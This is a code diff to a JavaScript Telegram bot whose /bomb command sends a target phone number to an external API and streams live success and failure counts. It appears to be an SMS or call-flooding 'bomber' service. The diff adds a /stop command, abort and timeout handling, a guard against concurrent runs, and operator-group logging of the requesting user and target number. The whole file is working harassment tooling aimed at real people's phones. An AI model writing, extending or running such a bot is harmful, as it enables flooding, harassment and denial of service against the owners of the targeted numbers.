@@ -25,6 +25,7 @@ Example /bomb 999999999`;
 
 const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
 const cooldown = new Map();
+const activeRuns = new Map(); // key: `${chatId}:${userId}` -> AbortController
 
 function escapeHtml(str) {
   return String(str ?? "")
@@ -118,7 +119,7 @@ function formatLiveMessage(state) {
   return lines.join("\n").slice(0, 4000);
 }
 
-async function runBombStream(num, chatId, messageId) {
+async function runBombStream(num, chatId, messageId, signal) {
   const url = new URL(API_BASE);
   url.searchParams.set("num", num);
   url.searchParams.set("delay", "1");
@@ -126,7 +127,7 @@ async function runBombStream(num, chatId, messageId) {
 
   const res = await fetch(url, {
     headers: { Accept: "text/event-stream" },
-    signal: AbortSignal.timeout(180000),
+    signal,
   });
 
   if (!res.ok || !res.body) {
@@ -211,44 +212,53 @@ async function runBombStream(num, chatId, messageId) {
     }
   };
 
-  while (true) {
-    const { value, done } = await reader.read();
-    if (done) break;
-    buffer += decoder.decode(value, { stream: true });
+  try {
+    while (true) {
+      if (signal.aborted) {
+        throw new DOMException("Stopped by user", "AbortError");
+      }
+      const { value, done } = await reader.read();
+      if (done) break;
+      buffer += decoder.decode(value, { stream: true });
 
-    const parts = buffer.split("\n\n");
-    buffer = parts.pop() || "";
+      const parts = buffer.split("\n\n");
+      buffer = parts.pop() || "";
 
-    for (const block of parts) {
-      const dataLines = block
+      for (const block of parts) {
+        const dataLines = block
+          .split("\n")
+          .filter((l) => l.startsWith("data:"))
+          .map((l) => l.slice(5).trim());
+
+        if (dataLines.length === 0) continue;
+        const rawJson = dataLines.join("\n");
+        try {
+          await handleEvent(JSON.parse(rawJson));
+        } catch {}
+      }
+    }
+
+    if (buffer.trim() && !signal.aborted) {
+      const rawJson = buffer
         .split("\n")
         .filter((l) => l.startsWith("data:"))
-        .map((l) => l.slice(5).trim());
-
-      if (dataLines.length === 0) continue;
-      const rawJson = dataLines.join("\n");
-      try {
-        await handleEvent(JSON.parse(rawJson));
-      } catch {}
+        .map((l) => l.slice(5).trim())
+        .join("\n");
+      if (rawJson) {
+        try {
+          await handleEvent(JSON.parse(rawJson));
+        } catch {}
+      }
     }
-  }
 
-  if (buffer.trim()) {
-    const rawJson = buffer
-      .split("\n")
-      .filter((l) => l.startsWith("data:"))
-      .map((l) => l.slice(5).trim())
-      .join("\n");
-    if (rawJson) {
-      try {
-        await handleEvent(JSON.parse(rawJson));
-      } catch {}
-    }
+    state.phase = "completed";
+    await flushEdit(true);
+    return state;
+  } finally {
+    try {
+      await reader.cancel();
+    } catch {}
   }
-
-  state.phase = "completed";
-  await flushEdit(true);
-  return state;
 }
 
 async function handleMessage(msg) {
@@ -259,8 +269,25 @@ async function handleMessage(msg) {
   const text = (msg.text || "").trim();
   if (!chatId || !text) return;
 
+  const runKey = `${chatId}:${userId}`;
+
   if (text === "/start" || text.startsWith("/start ")) {
     await tg("sendMessage", { chat_id: chatId, text: START_TEXT });
+    return;
+  }
+
+  if (text === "/stop" || text.startsWith("/stop ")) {
+    const controller = activeRuns.get(runKey);
+    if (!controller) {
+      await tg("sendMessage", { chat_id: chatId, text: "No active bomb running." });
+      return;
+    }
+    controller.abort();
+    activeRuns.delete(runKey);
+    await tg("sendMessage", { chat_id: chatId, text: "Stopped bombing." });
+    await notifyGroup(
+      `🛑 Bomb Stopped\nUser: ${escapeHtml(firstName)} (${escapeHtml(username)}, ID: <a href="tg://openmessage?user_id=${escapeHtml(userId)}">LINK</a>)\nChat ID: ${escapeHtml(chatId)}`
+    );
     return;
   }
 
@@ -270,6 +297,14 @@ async function handleMessage(msg) {
       await tg("sendMessage", {
         chat_id: chatId,
         text: "Invalid number. Example: /bomb 9999999999",
+      });
+      return;
+    }
+
+    if (activeRuns.has(runKey)) {
+      await tg("sendMessage", {
+        chat_id: chatId,
+        text: "Already running. Send /stop first.",
       });
       return;
     }
@@ -292,25 +327,43 @@ async function handleMessage(msg) {
       `📣 Bomb Triggered\nUser: ${escapeHtml(firstName)} (${escapeHtml(username)}, ID: ${userLink})\nTarget: ${escapeHtml(rawNum)}\nChat ID: ${escapeHtml(chatId)}`
     );
 
+    const controller = new AbortController();
+    const timeoutId = setTimeout(() => controller.abort(), 180000);
+    activeRuns.set(runKey, controller);
+
     try {
-      const state = await runBombStream(rawNum, chatId, messageId);
+      const state = await runBombStream(rawNum, chatId, messageId, controller.signal);
       await notifyGroup(
         `✅ Bomb Done\nTarget: ${escapeHtml(rawNum)}\nSuccess: ${state.successList.length} | Failed: ${state.failedList.length}`
       );
     } catch (err) {
-      const errMsg = err?.message || "stream error";
+      const stoppedByUser = controller.signal.aborted && err?.message === "Stopped by user";
+      const errMsg = stoppedByUser
+        ? "Stopped by user (/stop)"
+        : err?.name === "AbortError"
+          ? "The operation was aborted due to timeout"
+          : err?.message || "stream error";
+
       if (messageId) {
         await tg("editMessageText", {
           chat_id: chatId,
           message_id: messageId,
-          text: `Started bombing on ${rawNum}\nAPI error: ${errMsg}`,
+          text: `Started bombing on ${rawNum}\nStatus: ${errMsg}`,
         }).catch(() => {});
       } else {
         await tg("sendMessage", { chat_id: chatId, text: `API error: ${errMsg}` });
       }
-      await notifyGroup(
-        `❌ Bomb Failed\nTarget: ${escapeHtml(rawNum)}\nError: ${escapeHtml(errMsg)}`
-      );
+
+      if (!stoppedByUser) {
+        await notifyGroup(
+          `❌ Bomb Failed\nTarget: ${escapeHtml(rawNum)}\nError: ${escapeHtml(errMsg)}`
+        );
+      }
+    } finally {
+      clearTimeout(timeoutId);
+      if (activeRuns.get(runKey) === controller) {
+        activeRuns.delete(runKey);
+      }
     }
   }
 }
